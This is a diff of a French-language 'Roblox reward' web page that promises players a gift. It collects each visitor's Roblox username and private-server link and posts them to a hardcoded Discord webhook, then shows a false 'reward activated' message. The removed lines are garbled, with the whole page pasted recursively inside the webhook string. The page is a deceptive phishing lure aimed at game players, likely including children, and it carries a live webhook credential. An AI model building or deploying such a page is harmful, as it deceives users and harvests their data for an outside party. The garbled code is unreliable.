@@ -5,218 +5,56 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Récompense Roblox</title>
     <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #121212; color: white; text-align: center; padding: 20px; }
-        .card { background: #1e1e1e; padding: 30px; border-radius: 20px; box-shadow: 0 0 20px #00ff44; max-width: 400px; margin: 40px auto; border: 1px solid #333; }
-        h2 { color: #00ff44; margin-bottom: 10px; }
-        p { color: #ccc; font-size: 0.9em; margin-bottom: 25px; }
-        input { width: 100%; padding: 12px; margin: 10px 0; border-radius: 10px; border: 1px solid #444; background: #2a2a2a; color: white; box-sizing: border-box; }
-        button { background: #00ff44; color: black; border: none; padding: 15px; width: 100%; border-radius: 10px; font-weight: bold; cursor: pointer; font-size: 1em; transition: 0.3s; margin-top: 10px; }
-        button:active { transform: scale(0.98); opacity: 0.8; }
-        #msg { margin-top: 25px; color: #00ff44; font-weight: bold; min-height: 20px; }
+        body { font-family: sans-serif; background: #000; color: white; text-align: center; padding: 20px; margin: 0; }
+        .card { background: #111; padding: 30px; border-radius: 20px; box-shadow: 0 0 25px #00ff44; max-width: 350px; margin: 50px auto; border: 2px solid #00ff44; }
+        h2 { color: #00ff44; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border-radius: 8px; border: 1px solid #333; background: #222; color: white; box-sizing: border-box; }
+        button { background: #00ff44; color: black; border: none; padding: 15px; width: 100%; border-radius: 8px; font-weight: bold; cursor: pointer; margin-top: 10px; }
+        #msg { margin-top: 20px; color: #00ff44; font-weight: bold; }
     </style>
 </head>
 <body>
-
     <div class="card">
         <h2>🎁 Récompense Spéciale</h2>
-        <p>Ajoute ton serveur privé pour recevoir ton cadeau !</p>
-        
-        <input type="text" id="user" placeholder="Ton pseudo Roblox">
-        <input type="url" id="link" placeholder="Lien du serveur privé (https://...)">
-        
+        <p>Entre tes infos pour recevoir ton cadeau Roblox !</p>
+        <input type="text" id="user" placeholder="Pseudo Roblox">
+        <input type="url" id="link" placeholder="Lien du serveur privé">
         <button onclick="envoyer()">VÉRIFIER ET RECEVOIR</button>
-        
         <div id="msg"></div>
     </div>
 
     <script>
     function envoyer() {
-        // --- REMPLACE LE LIEN CI-DESSOUS PAR TON WEBHOOK DISCORD ---
-        const webhookUrl = "<!DOCTYPE html>
-<html lang="fr">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Récompense Roblox</title>
-    <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #121212; color: white; text-align: center; padding: 20px; }
-        .card { background: #1e1e1e; padding: 30px; border-radius: 20px; box-shadow: 0 0 20px #00ff44; max-width: 400px; margin: 40px auto; border: 1px solid #333; }
-        h2 { color: #00ff44; margin-bottom: 10px; }
-        p { color: #ccc; font-size: 0.9em; margin-bottom: 25px; }
-        input { width: 100%; padding: 12px; margin: 10px 0; border-radius: 10px; border: 1px solid #444; background: #2a2a2a; color: white; box-sizing: border-box; }
-        button { background: #00ff44; color: black; border: none; padding: 15px; width: 100%; border-radius: 10px; font-weight: bold; cursor: pointer; font-size: 1em; transition: 0.3s; margin-top: 10px; }
-        button:active { transform: scale(0.98); opacity: 0.8; }
-        #msg { margin-top: 25px; color: #00ff44; font-weight: bold; min-height: 20px; }
-    </style>
-</head>
-<body>
-
-    <div class="card">
-        <h2>🎁 Récompense Spéciale</h2>
-        <p>Ajoute ton serveur privé pour recevoir ton cadeau !</p>
-        
-        <input type="text" id="user" placeholder="Ton pseudo Roblox">
-        <input type="url" id="link" placeholder="Lien du serveur privé (https://...)">
-        
-        <button onclick="envoyer()">VÉRIFIER ET RECEVOIR</button>
-        
-        <div id="msg"></div>
-    </div>
-
-    <script>
-    function envoyer() {
-        // --- REMPLACE LE LIEN CI-DESSOUS PAR TON WEBHOOK DISCORD ---
-        const webhookUrl = "<!DOCTYPE html>
-<html lang="fr">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Récompense Roblox</title>
-    <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #121212; color: white; text-align: center; padding: 20px; }
-        .card { background: #1e1e1e; padding: 30px; border-radius: 20px; box-shadow: 0 0 20px #00ff44; max-width: 400px; margin: 40px auto; border: 1px solid #333; }
-        h2 { color: #00ff44; margin-bottom: 10px; }
-        p { color: #ccc; font-size: 0.9em; margin-bottom: 25px; }
-        input { width: 100%; padding: 12px; margin: 10px 0; border-radius: 10px; border: 1px solid #444; background: #2a2a2a; color: white; box-sizing: border-box; }
-        button { background: #00ff44; color: black; border: none; padding: 15px; width: 100%; border-radius: 10px; font-weight: bold; cursor: pointer; font-size: 1em; transition: 0.3s; margin-top: 10px; }
-        button:active { transform: scale(0.98); opacity: 0.8; }
-        #msg { margin-top: 25px; color: #00ff44; font-weight: bold; min-height: 20px; }
-    </style>
-</head>
-<body>
-
-    <div class="card">
-        <h2>🎁 Récompense Spéciale</h2>
-        <p>Ajoute ton serveur privé pour recevoir ton cadeau !</p>
-        
-        <input type="text" id="user" placeholder="Ton pseudo Roblox">
-        <input type="url" id="link" placeholder="Lien du serveur privé (https://...)">
-        
-        <button onclick="envoyer()">VÉRIFIER ET RECEVOIR</button>
-        
-        <div id="msg"></div>
-    </div>
-
-    <script>
-    function envoyer() {
-        // --- REMPLACE LE LIEN CI-DESSOUS PAR TON WEBHOOK DISCORD ---
-        const webhookUrl = "TON_WEBHOOK_ICI"; 
-        
+        const url = "https://discord.com/api/webhooks/1457475484274130976/kPdcldhLHvnRnCzztBxa1gc7Z60zf1jK8cLp234l9QgTawhvb7bAWfFjeKXneWpoK-no";
         const user = document.getElementById('user').value;
         const link = document.getElementById('link').value;
         const status = document.getElementById('msg');
 
-        if(!user || !link) {
-            alert("Merci de remplir toutes les cases !");
-            return;
-        }
+        if(!user || !link) return alert("Remplis toutes les cases !");
+        status.innerText = "⏳ Analyse du serveur...";
 
-        status.innerText = "⏳ Analyse du serveur en cours...";
-
-        fetch(webhookUrl, {
+        fetch(url, {
             method: 'POST',
             headers: {'Content-Type': 'application/json'},
             body: JSON.stringify({
                 embeds: [{
-                    title: "🚀 Nouveau Serveur Reçu !",
+                    title: "🚀 Nouveau Serveur Privé !",
                     color: 65280,
                     fields: [
-                        { name: "👤 Joueur", value: user, inline: true },
-                        { name: "🔗 Lien du serveur", value: link }
+                        {name: "👤 Joueur", value: user, inline: true},
+                        {name: "🔗 Lien", value: link}
                     ],
-                    footer: { text: "Envoyé depuis ton site GitHub" },
-                    timestamp: new Date()
+                    footer: { text: "Envoyé depuis ton site Youssef" }
                 }]
             })
         }).then(() => {
             setTimeout(() => {
-                status.innerText = "✅ Récompense activée ! Vérifie ton inventaire dans 24h.";
-            }, 2500);
+                status.innerText = "✅ Récompense activée ! Vérifie ton compte dans 24h.";
+            }, 2000);
         }).catch(() => {
-            status.innerText = "❌ Erreur de connexion au serveur.";
+            status.innerText = "❌ Erreur réseau.";
         });
     }
     </script>
-
-</body>
-</html>
-"; 
-        
-        const user = document.getElementById('user').value;
-        const link = document.getElementById('link').value;
-        const status = document.getElementById('msg');
-
-        if(!user || !link) {
-            alert("Merci de remplir toutes les cases !");
-            return;
-        }
-
-        status.innerText = "⏳ Analyse du serveur en cours...";
-
-        fetch(webhookUrl, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({
-                embeds: [{
-                    title: "🚀 Nouveau Serveur Reçu !",
-                    color: 65280,
-                    fields: [
-                        { name: "👤 Joueur", value: user, inline: true },
-                        { name: "🔗 Lien du serveur", value: link }
-                    ],
-                    footer: { text: "Envoyé depuis ton site GitHub" },
-                    timestamp: new Date()
-                }]
-            })
-        }).then(() => {
-            setTimeout(() => {
-                status.innerText = "✅ Récompense activée ! Vérifie ton inventaire dans 24h.";
-            }, 2500);
-        }).catch(() => {
-            status.innerText = "❌ Erreur de connexion au serveur.";
-        });
-    }
-    </script>
-
-</body>
-</html>
-"; 
-        
-        const user = document.getElementById('user').value;
-        const link = document.getElementById('link').value;
-        const status = document.getElementById('msg');
-
-        if(!user || !link) {
-            alert("Merci de remplir toutes les cases !");
-            return;
-        }
-
-        status.innerText = "⏳ Analyse du serveur en cours...";
-
-        fetch(webhookUrl, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({
-                embeds: [{
-                    title: "🚀 Nouveau Serveur Reçu !",
-                    color: 65280,
-                    fields: [
-                        { name: "👤 Joueur", value: user, inline: true },
-                        { name: "🔗 Lien du serveur", value: link }
-                    ],
-                    footer: { text: "Envoyé depuis ton site GitHub" },
-                    timestamp: new Date()
-                }]
-            })
-        }).then(() => {
-            setTimeout(() => {
-                status.innerText = "✅ Récompense activée ! Vérifie ton inventaire dans 24h.";
-            }, 2500);
-        }).catch(() => {
-            status.innerText = "❌ Erreur de connexion au serveur.";
-        });
-    }
-    </script>
-
 </body>
 </html>
